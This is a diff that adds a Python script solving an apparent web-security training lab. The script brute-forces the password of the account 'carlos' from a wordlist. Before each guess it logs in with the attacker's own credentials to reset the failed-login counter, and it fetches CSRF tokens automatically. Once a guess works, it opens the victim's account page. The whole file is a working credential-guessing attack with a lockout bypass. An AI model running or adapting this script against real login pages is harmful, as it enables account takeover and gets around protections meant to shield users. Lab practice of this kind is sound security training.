@@ -1,1 +1,68 @@
+import re
+import requests
 
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+
+PASSWORDS_FILE = "passwords.txt"   
+MY_USER, MY_PASS = "wiener", "peter"
+VICTIM = "carlos"
+
+
+def load_list(path):
+    with open(path, encoding="utf-8") as f:
+        return [line.strip() for line in f if line.strip()]
+
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+
+def attempt(username, password):
+    """One login attempt in a new session. Redirects are not followed, so a 302 means success."""
+    session = requests.Session()
+    page = session.get(login_url, timeout=10)
+    data = {'username': username, 'password': password}
+    token = get_csrf(page.text)
+    if token:
+        data['csrf'] = token
+    response = session.post(login_url, data=data, allow_redirects=False, timeout=10)
+    return session, response
+
+
+
+passwords = load_list(PASSWORDS_FILE)
+print(f"[*] Trying {len(passwords)} passwords for {VICTIM}, resetting the counter with my own login...")
+
+found_session = None
+found_password = None
+
+for pwd in passwords:
+    
+    _, mine = attempt(MY_USER, MY_PASS)
+    if mine.status_code != 302:
+        print("[*] My login did not succeed, so the counter may not reset. Stopping.")
+        exit(1)
+
+
+    session, guess = attempt(VICTIM, pwd)
+    if guess.status_code == 302:
+        found_session = session
+        found_password = pwd
+        print(f"[*] Password found for {VICTIM}: {pwd}")
+        break
+
+if found_password is None:
+    print("[*] No password matched. Check the wordlist and that the lab is not blocking you.")
+    exit(1)
+
+
+account = found_session.get(f"{base_url}/my-account", timeout=10)
+if VICTIM in account.text:
+    print(f"[*] Account page for {VICTIM} loaded.")
+else:
+    print(f"[*] Account page did not show {VICTIM}. Status: {account.status_code}")
+
+print("[*] Check the lab banner to confirm it is solved.")
